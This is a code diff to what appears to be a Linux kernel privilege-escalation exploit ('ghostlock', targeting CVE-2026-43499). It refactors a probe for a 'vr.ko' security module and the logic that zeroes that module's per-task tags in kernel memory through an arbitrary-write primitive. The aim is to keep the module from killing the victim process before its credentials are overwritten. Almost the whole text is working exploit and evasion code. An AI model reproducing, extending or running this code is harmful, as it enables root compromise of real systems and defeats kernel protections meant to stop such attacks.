@@ -27,6 +27,7 @@
 #include "support/decls.hpp"
 #include "support/fatal_error.hpp"
 #include "support/run_state.hpp"
+#include "vrko/vrko_tag.h"
 
 #include <fcntl.h>
 #include <sys/stat.h>
@@ -43,51 +44,11 @@
 
 namespace ghostlock::session::backend {
     namespace {
-        /* One /proc/modules probe result. The name is kept (the old boolean
-         * could not tell "read and matched" from "unreadable, assumed loaded"),
-         * because the diagnostic copy below needs the file name. */
-        struct VrProbe {
-            int32_t needed = 1;
-            int32_t readable = 0;
-            char name[64] = {};
-        };
-
-        VrProbe probe_vr_module() {
-            VrProbe result;
-            result.needed = 1; /* /proc/modules unreadable: assume loaded */
-            FILE *m = fopen("/proc/modules", "r");
-            if (m == nullptr) return result;
-            auto close_modules = ghostlock::support::make_scope_exit(
-                [m]() noexcept { fclose(m); });
-            result.readable = 1;
-            result.needed = 0;
-            std::array<char, 256> mod{};
-            while (fgets(mod.data(), static_cast<int32_t>(mod.size()), m)) {
-                const std::string_view line(mod.data());
-                const bool vr_prefix =
-                        line.size() >= 2 &&
-                        (line[0] == 'v' || line[0] == 'V') &&
-                        (line[1] == 'r' || line[1] == 'R');
-                if (!(vr_prefix && line.size() > 2 &&
-                      (line[2] == ' ' || line[2] == '_'))) {
-                    continue;
-                }
-                result.needed = 1;
-                /* The name becomes a path component: keep [A-Za-z0-9_-] only. */
-                size_t kept = 0;
-                for (size_t i = 0; i < line.size() && kept + 1 < sizeof(result.name); i++) {
-                    const char c = line[i];
-                    if (c == ' ' || c == '\t' || c == '\r' || c == '\n') break;
-                    if ((c >= 'a' && c <= 'z') || (c >= 'A' && c <= 'Z') ||
-                        (c >= '0' && c <= '9') || c == '_' || c == '-') {
-                        result.name[kept++] = c;
-                    }
-                }
-                result.name[kept] = '\0';
-                break;
-            }
-            return result;
-        }
+        /* The /proc/modules probe and its name sanitisation live in the shared
+         * vr.ko policy (src/core/vrko/vrko_tag.c), so the timer tool reads the
+         * module list with exactly the same rule. `present` replaces the old
+         * `needed`; an unreadable file still means "assume loaded". */
+        using VrProbe = vrko_probe;
 
         /* Copy the loaded module's file and a small manifest into the app's run
          * folder, which the exporter zips whole. Best effort by design: every
@@ -102,7 +63,7 @@ namespace ghostlock::session::backend {
             if (manifest != nullptr) {
                 fprintf(manifest, "module=%s\n", probe.name);
                 fprintf(manifest, "probe_readable=%d\n", probe.readable);
-                fprintf(manifest, "probe_needed=%d\n", probe.needed);
+                fprintf(manifest, "probe_needed=%d\n", probe.present);
             }
             if (!probe.name[0]) {
                 if (manifest != nullptr) fprintf(manifest, "result=no-name\n");
@@ -425,14 +386,14 @@ namespace ghostlock::session::backend {
                 static VrProbe vr{};
                 static bool vr_probed = false;
                 if (!vr_probed) {
-                    vr = probe_vr_module();
+                    vrko_probe_modules(&vr);
                     vr_probed = true;
                     pr_info("vr.ko probe: /proc/modules readable=%d name=%s\n",
                             vr.readable, vr.name[0] ? vr.name : "<none>");
                     /* Before the tag writes: if the tag-B write is the thing that
                      * kills this device, the module copy is already in the run
                      * folder and the export carries it. */
-                    if (vr.needed) {
+                    if (vr.present) {
                         capture_vr_module(vr, config::runtime_config_snapshot().run_dir);
                     }
                 }
@@ -440,58 +401,63 @@ namespace ghostlock::session::backend {
                 /* The user's tri-state choice decides. The version and probe
                  * only feed the recommendation Auto resolves to; On/Off is
                  * final, including the 5.x scs_sp direction and a run with no
-                 * module detected. Both are warned about and logged. */
+                 * module detected. Both are warned about and logged. The
+                 * decision, its reason strings and the target addresses are the
+                 * shared policy in src/core/vrko/vrko_tag.c. */
                 const config::VrKoMode vr_mode =
                         config::runtime_config_snapshot().vrko_tag_clear;
                 const uint8_t vr_kernel_major = g_exploit_session.profile.kernel_major();
-                const bool vr_version_ok = vr_kernel_major >= 6;
-                const bool vr_recommended = vr.needed && vr_version_ok;
-                bool vr_write_tags = false;
-                const char *vr_reason = "auto-no-module";
-                switch (vr_mode) {
-                    case config::VrKoMode::On:
-                        vr_write_tags = true;
-                        vr_reason = "user-on";
-                        break;
-                    case config::VrKoMode::Off:
-                        vr_reason = "user-off";
-                        break;
-                    case config::VrKoMode::Auto:
-                        vr_write_tags = vr_recommended;
-                        vr_reason = !vr.needed ? "auto-no-module"
-                                    : !vr_version_ok ? "auto-kernel-major"
-                                    : "auto-recommended";
-                        break;
-                }
+                const vrko_decision vr_decision = vrko_decide(
+                        static_cast<int>(vr_mode), static_cast<int>(vr_kernel_major), &vr);
+                const bool vr_recommended = vr_decision.recommended != 0;
+                const bool vr_write_tags = vr_decision.clear != 0;
+                const char *vr_reason = vr_decision.reason;
                 pr_info("vr.ko tag clear: mode=%s recommended=%d effective=%d kernel_major=%u probe=%d reason=%s\n",
                         config::vr_ko_mode_name(vr_mode), vr_recommended ? 1 : 0,
                         vr_write_tags ? 1 : 0, static_cast<unsigned>(vr_kernel_major),
-                        vr.needed, vr_reason);
+                        vr.present, vr_reason);
                 if (vr_write_tags && !vr_recommended) {
                     pr_warning("vr.ko tag clear: user override forces the tag writes "
                                "(recommended=0 kernel_major=%u probe=%d)\n",
-                               static_cast<unsigned>(vr_kernel_major), vr.needed);
+                               static_cast<unsigned>(vr_kernel_major), vr.present);
                 }
 
-                int32_t vr_ok = 1;
                 if (vr_write_tags) {
-                    /* 1) Clear thread_info.flags word (covers tag A + tracepoint bit) */
-                    const memory::WriteRequest flags_request = memory::WriteRequest::make(
-                        child_task + kernel::TASK_THREAD_INFO_FLAGS_OFF, memory::WriteMode::Zero, 1);
-                    vr_ok &= Cve2026_43499Policy::template attack_write<M>(session, flags_request, "VR: flags+tagA");
+                    /* The two zero writes, in the shared order: the flags word
+                     * (tag A + tracepoint bit) first, then tag B's aligned
+                     * window. Fail closed: a partial clear is the (0,1) state
+                     * the module kills unconditionally at the next syscall
+                     * return, so the victim is retired here and W2 is never
+                     * attempted on it. */
+                    vrko_targets vr_targets{};
+                    vrko_plan(child_task, &vr_targets);
+                    auto vr_write_zero = [](void *ctx, unsigned long long addr,
+                                            const char *what) -> int {
+                        auto *target_session = static_cast<ExploitSession *>(ctx);
+                        const memory::WriteRequest request = memory::WriteRequest::make(
+                                static_cast<uintptr_t>(addr), memory::WriteMode::Zero, 1);
+                        return Cve2026_43499Policy::template attack_write<M>(
+                                       *target_session, request, what)
+                               ? 0
+                               : -1;
+                    };
+                    const int vr_clear_status =
+                            vrko_clear(&vr_targets, vr_write_zero, &session);
 
-                    /* 2) Clear tag B (64-bit aligned down). Belt-and-suspenders. */
-                    if (vr_ok) {
-                        uintptr_t tagb_align = (child_task + VR_TAG_B_OFF) & ~7ULL;
-                        const memory::WriteRequest tagb_request =
-                                memory::WriteRequest::make(tagb_align, memory::WriteMode::Zero, 1);
-                        vr_ok &= Cve2026_43499Policy::template attack_write<M>(session, tagb_request, "VR: tagB");
-                    }
-
-                    if (vr_ok) {
+                    if (vr_clear_status == VRKO_CLEAR_OK) {
                         pr_success("VR.ko per-task tags cleared\n");
                     } else {
-                        pr_warning("VR.ko tag clear failed; child may be killed during W2 verify\n");
+                        pr_warning("VR.ko tag clear failed (phase=%s); retiring the "
+                                   "victim, no credential write this round\n",
+                                   vr_clear_status == VRKO_CLEAR_FLAGS_FAILED
+                                           ? "flags"
+                                           : "tagB");
+                        write(pipes.cmd_write.get(), "X", 1);
+                        pipes.cmd_write.reset();
+                        pipes.uid_read.reset();
+                        waitpid(pipes.child(), nullptr, WNOHANG);
+                        child_alive = 0;
+                        return VictimRound::Failed;
                     }
                 }
             }
